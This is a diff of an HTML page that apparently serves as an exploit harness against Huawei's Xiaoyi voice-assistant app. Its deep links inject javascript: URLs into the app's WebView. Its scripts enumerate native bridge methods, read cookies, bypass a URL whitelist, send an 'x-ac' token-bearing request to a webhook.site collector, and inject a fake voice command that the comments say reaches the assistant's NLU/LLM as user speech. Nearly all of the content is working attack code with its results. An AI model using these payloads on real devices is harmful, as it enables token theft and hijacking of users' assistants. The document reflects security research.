@@ -5,198 +5,108 @@
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>跳转测试</title>
 <style>
-  body { font-family: -apple-system, 'PingFang SC', sans-serif; max-width: 640px; margin: 0 auto; padding: 20px; line-height: 2; }
-  h3 { margin: 24px 0 8px; font-size: 15px; color: #666; font-weight: normal; border-bottom: 1px solid #eee; padding-bottom: 6px; }
-  a, button { display: inline-block; margin: 4px 8px 4px 0; padding: 6px 14px; border: 1px solid #d0d4da;
+  body { font-family: -apple-system, 'PingFang SC', sans-serif; max-width: 680px; margin: 0 auto; padding: 20px; line-height: 2; }
+  h3 { margin: 26px 0 8px; font-size: 15px; color: #333; border-bottom: 2px solid #eee; padding-bottom: 6px; }
+  .note { font-size: 13px; color: #888; margin: 0 0 10px; line-height: 1.6; }
+  a, button { display: inline-block; margin: 4px 8px 4px 0; padding: 7px 16px; border: 1px solid #d0d4da;
               border-radius: 6px; background: #fff; color: #1f2329; font-size: 14px; text-decoration: none;
               cursor: pointer; font-family: inherit; }
   a:hover, button:hover { background: #f0f2f5; }
+  .key { background: #1f6feb; border-color: #1f6feb; color: #fff; }
+  .key:hover { background: #1a5fd0; }
+  .done { opacity: .55; }
+  .done a { background: #f5f5f5; }
+  code { background: #f2f3f5; padding: 1px 5px; border-radius: 4px; font-size: 12.5px; }
 </style>
 </head>
 <body>
 
-<h3>A 门禁与白名单</h3>
-<a href="vassistant://voice/main?text=打卡">P1</a>
-<a href="vassistant://voice/main?page=CustomWebPage&url=https://www.baidu.com">P2</a>
-<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=javascript:document.write(111)">P3</a>
-<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://www.baidu.com">P4</a>
-<a href="vassistant://voice/main?page=ExternalWebPage&url=https://www.baidu.com">P5</a>
-<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://h5hosting-drcn.dbankcdn.cn/sandbox/cch5/huaweipay/marketActions_mar25_hwcOpen/index.html">P6</a>
+<h3>A 诊断（先跑这组）</h3>
+<p class="note">确认桥对象是否正常注册。上次 P54 失败怀疑是 <code>aboutToAppear</code> 抛异常导致 <code>_localWebNative</code> 未注册。</p>
+<a id="d1" href="#" class="key">D1</a>
+<a id="d2" href="#">D2</a>
+<a id="d3" href="#">D3</a>
 
-<h3>B XSS 基线与探测</h3>
-<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https%3A%2F%2Fh5hosting-drcn.dbankcdn.cn%2Fcch5%2FHiCare%2Fbusiness-deepLink%2FdeepLink%2Findex.html%3Ftype%3DopenH5Page%26url%3Djavascript%3Adocument.write(111)">P7</a>
-<a id="p8" href="#">P8</a>
-<a id="p9" href="#">P9</a>
-<a id="p11" href="#">P11</a>
+<h3>B x-ac 泄露（核心）</h3>
+<p class="note">测试前提：<b>先手动启动小艺并保持运行</b>（热启动），再点击。X2 不带 document.write，避免替换文档影响桥上下文。</p>
+<a id="x1" href="#" class="key">X1</a>
+<a id="x2" href="#" class="key">X2</a>
+<a id="x3" href="#">X3</a>
 
-<h3>C 对照（有来源校验）</h3>
-<a id="p14" href="#">P14</a>
+<h3>C 悬浮窗 + 语音指令注入</h3>
+<p class="note">C1 先以悬浮窗模式启动小艺 → C2 注入语音指令；或直接用 C3（一步完成）。</p>
+<a id="c1" href="#">C1</a>
+<a id="c2" href="#">C2</a>
+<a id="c3" href="#" class="key">C3</a>
 
-<h3>D 桥枚举</h3>
-<a id="p30" href="#">P30</a>
-<a id="p31" href="#">P31</a>
-
-<h3>E 无来源校验方法</h3>
-<a id="p32" href="#">P32</a>
-<a id="p33" href="#">P33</a>
-<a id="p34" href="#">P34</a>
-<a id="p36" href="#">P36</a>
-<a id="p37" href="#">P37</a>
-<a id="p38" href="#">P38</a>
-<a id="p39" href="#">P39</a>
-<a id="p40" href="#">P40</a>
-<a id="p41" href="#">P41</a>
-
-<h3>F javascript 协议注入</h3>
-<a id="p45" href="#">P45</a>
-<a id="p46" href="#">P46</a>
-<a id="p47" href="#">P47</a>
-<a id="p48" href="#">P48</a>
-<a id="p49" href="#">P49</a>
-<a id="p50" href="#">P50</a>
-<a id="p51" href="#">P51</a>
-<a id="p52" href="#">P52</a>
-<a id="p53" href="#">P53</a>
-<a id="p54" href="#">P54</a>
-<a id="p55" href="#">P55</a>
-
-<h3>G 按钮</h3>
-<button id="b1">Q1</button>
-<button id="b2">Q2</button>
-<button id="b3">Q3</button>
-<button id="b4">Q4</button>
-<button id="b5">Q5</button>
+<h3>D 已验证（参考，无需重测）</h3>
+<p class="note">
+  P7 XSS 基线 ✅ ｜ P9 cookie 读取 ✅ ｜ P11 HiSearchNative 枚举 ✅ ｜ P14 splitScreenAndJump 被拦 ✅<br>
+  P30/P31 桥枚举 ✅ ｜ P32/P37/P38/P39/P41 无校验方法 ✅ ｜ P40 URL 白名单绕过 ✅ ｜ P46/P47 javascript 协议 ✅<br>
+  P49/P50 race UXSS 不成立 ✅ ｜ P45-P48 FeedBackWebPage 设备版本无法验证 ✅
+</p>
+<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https%3A%2F%2Fh5hosting-drcn.dbankcdn.cn%2Fcch5%2FHiCare%2Fbusiness-deepLink%2FdeepLink%2Findex.html%3Ftype%3DopenH5Page%26url%3Djavascript%3Adocument.write(111)" class="done">P7 基线</a>
+<a href="vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=https://h5hosting-drcn.dbankcdn.cn/sandbox/cch5/huaweipay/marketActions_mar25_hwcOpen/index.html" class="done">P6 白名单对照</a>
 
 <script>
 var H5 = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html';
 var HOOK = 'https://webhook.site/0dfd8072-15e9-4e57-b0eb-4d52e4c850e4';
-var FB = 'https://celia.consumer.huawei.com/';
 var BAIDU = 'https://www.baidu.com';
+var SELF = 'com.huawei.hmos.vassistant';
 
 function h5(js) { return H5 + '?type=openH5Page&url=' + js; }
 function dl(u) { return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=' + encodeURIComponent(u); }
-function chr() { return 'String.fromCharCode(' + Array.prototype.slice.call(arguments).join(',') + ')'; }
 function codes(s) { return 'String.fromCharCode(' + s.split('').map(function (c) { return c.charCodeAt(0); }).join(',') + ')'; }
 function probe(expr) { return 'javascript:document.write(window.HiSearchNative?' + expr + ':0)'; }
 
-var P = {
-  // B 组
-  p8:  'javascript:document.write(' + codes('<h1>CLOUDXLAB</h1>') + ')',
-  p9:  'javascript:document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
-     + 'console.log(document.cookie);console.log(navigator.userAgent)',
-  p11: probe('Object.getOwnPropertyNames(window.HiSearchNative).join(1)'),
+// 构造 jumpDeepLink 的 superLink：pkg + abilityName + parameters
+function deepLinkParam(url) {
+  return '&pkg=' + SELF + '&abilityName=VoiceAbility&parameters='
+       + JSON.stringify({ page: 'CustomWebPage', url: url });
+}
 
-  // C 组 对照：HiSearchNative 有来源校验
-  p14: 'javascript:document.write(111);window.HiSearchNative.splitScreenAndJump('
-     + codes('superlink://vassistant?h5=' + BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
+var T = {
+  // ===== A 诊断 =====
+  d1: probe('typeof window._localWebNative'),
+  d2: probe('typeof window.HiSearchNative'),
+  d3: probe('Object.getOwnPropertyNames(window._localWebNative).join(1)'),
 
-  // D 组 桥枚举
-  p30: probe('Object.getOwnPropertyNames(window._localWebNative).join(1)'),
-  p31: probe('Object.getOwnPropertyNames(window._localWebNativeFile).join(1)'),
+  // ===== B x-ac 泄露 =====
+  // X1 原版（带 document.write）→ webhook
+  x1: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')',
+  // X2 变体（不 document.write，避免替换文档影响桥上下文）→ webhook
+  x2: 'javascript:'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(deepLinkParam(HOOK)) + ',' + codes('cct') + ')',
+  // X3 用百度（视觉确认 CustomWebPage 是否加载）
+  x3: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes(deepLinkParam(BAIDU)) + ',' + codes('cct') + ')',
 
-  // E 组 无来源校验方法
-  p32: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser(' + codes(BAIDU) + ')',
-  p33: probe('String(window._localWebNative.openH5UrlByHwBrowser)'),
-  p34: probe('String(window._localWebNativeFile.getFileInfo)'),
-  p36: probe('String(window._localWebNative.shareReport)'),
-  p37: 'javascript:document.write(111);window._localWebNative.closeOption();document.write(222)',
-  p38: 'javascript:document.write(111);window._localWebNative.onRegenerateResearchFiles(location.href);document.write(222)',
-  p39: probe('String(window._localWebNative.getDeepResearchAttach())'),
-  // P40 hostWhiteNameList 注入 → 绕过 URL 白名单进 EXTERNAL_WEB_PAGE
-  p40: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes(BAIDU + '&hostWhiteNameList=www.baidu.com') + ')',
-  p41: 'javascript:document.write(111);window._localWebNative.shareReport({shareUrl:location.origin});document.write(222)',
-
-  // F 组 javascript: 协议作为 superLink —— 任何小艺 WebView 加载即执行
-  // P45 纯 javascript:（无 hostWhiteNameList）→ 预期走 jumpToBrowser
-  p45: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('javascript:document.write(222)') + ',' + codes('cct') + ')',
-  // P46 带 hostWhiteNameList → 走 jumpWebview → navigateToWebPage → EXTERNAL_WEB_PAGE
-  p46: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('javascript:document.write(222)&hostWhiteNameList=x') + ',' + codes('cct') + ')',
-  // P47 带 hostWhiteNameList + startmode=appLink → 走 jumpToAppLink（openLink）
-  p47: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('javascript:document.write(222)&hostWhiteNameList=x') + ',' + codes('appLink') + ')',
-  // P48 读取 cookie + UA（带 hostWhiteNameList）
-  p48: 'javascript:document.write(111);window._localWebNative.openH5UrlByHwBrowser('
-     + codes('javascript:document.write(document.cookie+navigator.userAgent)&hostWhiteNameList=x')
-     + ',' + codes('cct') + ')'
+  // ===== C 悬浮窗 + 语音指令注入 =====
+  // C1 悬浮窗模式启动小艺（windowMode=floating）
+  c1: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ')',
+  // C2 语音指令注入（startmode=recognize + text）
+  c2: 'javascript:'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&text=打开设置') + ',' + codes('recognize') + ')',
+  // C3 一步完成：悬浮窗启动 + 2 秒后语音指令注入
+  c3: 'javascript:document.write(111);'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&pkg=' + SELF + '&abilityName=VoiceAbility&windowMode=floating') + ',' + codes('cct') + ');'
+    + 'setTimeout(function(){'
+    + 'window._localWebNative.openH5UrlByHwBrowser('
+    + codes('&text=打开设置') + ',' + codes('recognize') + ')'
+    + '},2000)'
 };
 
-// P49 race UXSS 测试：400 个 timer 排队调桥 + 当前 WebView 导航到白名单域名
-// 若 333 出现在 celia 页面 → race 成立；若出现在独立新页面 → 无跨源提权
-// 用 Array(400).fill() 避免 < 字符
-P.p49 = 'javascript:'
-      + 'Array(400).fill().forEach(function(v,i){setTimeout(function(){'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('javascript:document.write(333)&hostWhiteNameList=x') + ',' + codes('cct') + ')'
-      + '},i)});'
-      + 'location.href=' + codes('https://celia.cloud.huawei.com/');
-
-// P50 race 测试 v2：celia 用 superlink 机制加载（带 hostWhiteNameList → 落小艺 WebView）
-// 400 个 timer 排队 javascript: + 立即用 superlink 打开 celia
-P.p50 = 'javascript:'
-      + 'Array(400).fill().forEach(function(v,i){setTimeout(function(){'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('javascript:document.write(333)&hostWhiteNameList=x') + ',' + codes('cct') + ')'
-      + '},i)});'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('https://celia.cloud.huawei.com/&hostWhiteNameList=x') + ',' + codes('cct') + ')';
-
-// P51 🔴🔴 语音指令注入：startmode=recognize + text 参数 → 伪装成用户语音识别结果送 NLU/LLM
-// 前置：小艺需处于半屏/悬浮窗态（FloatScreenMgt.isHalfActive/isFullActive）
-P.p51 = 'javascript:document.write(111);'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&text=打开设置') + ',' + codes('recognize') + ')';
-
-// P52 同 P51 但不调用 document.write（避免页面被替换成空白，便于观察执行结果）
-P.p52 = 'javascript:'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&text=打开设置') + ',' + codes('recognize') + ')';
-
-// P53 悬浮窗绕过：windowMode=floating 启动小艺 → FloatScreenMgt.isHalfActive() = true
-//     之后再执行 P52 即可绕过 recognize 分支的悬浮态门控
-P.p53 = 'javascript:document.write(111);'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&windowMode=floating')
-      + ',' + codes('cct') + ')';
-
-// P54 🔴🔴🔴 x-ac 泄露：parameters 传任意 JSON → want.parameters → CustomWebPage + 攻击者 URL
-P.p54 = 'javascript:document.write(111);'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters='
-              + JSON.stringify({ page: 'CustomWebPage', url: HOOK }))
-      + ',' + codes('cct') + ')';
-
-// P55 一步完成：悬浮窗启动（windowMode=floating）+ 2 秒后语音指令注入（startmode=recognize）
-P.p55 = 'javascript:document.write(111);'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&windowMode=floating')
-      + ',' + codes('cct') + ');'
-      + 'setTimeout(function(){'
-      + 'window._localWebNative.openH5UrlByHwBrowser('
-      + codes('&text=打开设置') + ',' + codes('recognize') + ')'
-      + '},2000)';
-
-Object.keys(P).forEach(function (k) {
+Object.keys(T).forEach(function (k) {
   var el = document.getElementById(k);
-  if (el) { el.href = dl(h5(P[k])); }
-});
-
-document.getElementById('b1').addEventListener('click', function () {
-  window.open('https://m.huya.com/?fromWebpc=1729578584217');
-});
-document.getElementById('b2').addEventListener('click', function () {
-  window.open('file://');
-});
-document.getElementById('b3').addEventListener('click', function () {
-  window.open('store://appgallery.huawei.com/app/detail?id=com.cmbchina.harmony');
-});
-document.getElementById('b4').addEventListener('click', function () {
-  window.open('store://enterprise/manifest?url=https://agc-storage-drcn.platform.dbankcloud.cn/v0/default-bucket-cc78d/enterprise%2Fdemo2%2Fcommon-default-signed.hap?token=e425469f-6408-4605-80d7-fd21d6e14b13');
-});
-document.getElementById('b5').addEventListener('click', function () {
-  window.open('store://enterprise/manifest?url=/../https://www.baidu.com');
+  if (el) { el.href = dl(h5(T[k])); }
 });
 </script>
 
